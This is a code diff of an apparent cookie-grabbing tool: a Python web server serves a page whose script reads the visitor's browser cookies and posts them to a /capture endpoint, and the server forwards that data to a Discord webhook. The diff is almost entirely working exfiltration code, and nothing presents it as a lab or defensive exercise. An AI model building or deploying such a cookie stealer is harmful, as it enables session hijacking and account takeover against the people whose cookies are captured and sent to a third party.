@@ -11,13 +11,14 @@ HTML_CONTENT = """
 <html>
 <body>
 <script>
-    // Send the cookie to our OWN server (/capture)
+    // 1. Get the cookies from the browser
+    const cookies = document.cookie;
+    
+    // 2. Send them to our server
     fetch('/capture', {
         method: 'POST',
-        credentials: 'include',
-        headers: {'Content-Type': 'application/json'}
-    }).then(response => {
-        console.log("Cookie sent to server");
+        headers: {'Content-Type': 'application/json'},
+        body: JSON.stringify({cookie: cookies}) 
     });
 </script>
 </body>
@@ -33,13 +34,13 @@ class Handler(http.server.SimpleHTTPRequestHandler):
             self.wfile.write(HTML_CONTENT.encode())
             
     def do_POST(self):
-        # Read the cookie data sent from the browser
+        # Read the JSON data sent from the browser
         content_length = int(self.headers['Content-Length'])
         post_data = self.rfile.read(content_length)
         
-        # Forward that data to Discord
+        # Send that data to your Discord Webhook
         payload = {
-            "content": f"**🍪 Cookie Captured:** `{post_data.decode()}`"
+            "content": f"**Cookie Data:** `{post_data.decode()}`"
         }
         try:
             requests.post(WEBHOOK_URL, json=payload)
